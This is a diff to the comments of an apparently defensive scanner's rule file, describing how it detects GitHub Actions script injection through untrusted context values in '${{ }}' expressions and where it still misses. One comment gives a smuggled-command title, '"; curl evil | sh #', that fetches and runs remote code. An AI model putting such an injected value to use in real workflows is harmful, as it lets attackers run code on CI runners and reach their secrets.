@@ -350,19 +350,28 @@ sql	execSQL(	db.execSQL(sql);
 # review, discussion, commit or branch name) is pasted into the step's
 # script text before the shell runs, so a title such as
 # `"; curl evil | sh #` runs as a command. A row starting with "${{" is
-# an expression row (#585, #622, ADR 0017 amendments): its rest is
-# lowercase names joined by "."; it matches "${{", then the names in any
+# an expression row (#585, #622, #621, ADR 0017 amendments): its rest is
+# lowercase names joined by "."; it matches the names anywhere inside an
+# expression, from "${{" to the next "}}" (or the file end), where a name
+# does not follow "." or another name byte: after "${{", an operator, a
+# parenthesis or a comma, inside format(...) or join(...), or second, as
+# in "${{ github.ref || github.head_ref }}". An expression that opens on
+# an if: key (the line's first token "if:" or "- if:") only matches
+# right after "${{", as before #621: a condition pastes nothing into a
+# script. The names match in any
 # ASCII letter case, each after the first written ".name" or "['name']"
 # (the last name is a prefix, so its "']" is not needed), with any
 # whitespace the runner skips (spaces, tabs, line breaks and the
-# non-ASCII .NET whitespace such as U+00A0) after "${{", around "." and
+# non-ASCII .NET whitespace such as U+00A0) before the first, around "." and
 # inside "[ ]", as the Actions evaluator reads them. A row
 # "${{ fn(names" names a call, closed or not by ")": it matches fn in any
 # case, then any whitespace and "(", wherever the call sits in an
 # expression (the toJSON rows below). Still missed, left to
 # discovery: a non-ASCII index string, and a context that is not first in
-# the expression (after an operator or parenthesis, or wrapped:
-# join(...), format(...)). Lines outside a script also hit: the env: or
+# an expression opened on an if: key line, up to its "}}" even on later
+# lines (rightly so for a condition). Read by line, not by YAML: the lines of an "if: |" or "if: >" block
+# scalar and a flow-mapping { if: ... } are no if: key, so a context
+# anywhere in them hits (a false positive). Lines outside a script also hit: the env: or
 # with: line that moves such a value into a variable or an action input
 # (only its "$VAR" use is safe, and that line does not hit), a
 # concurrency group:, cache key: or run-name: holding github.head_ref,
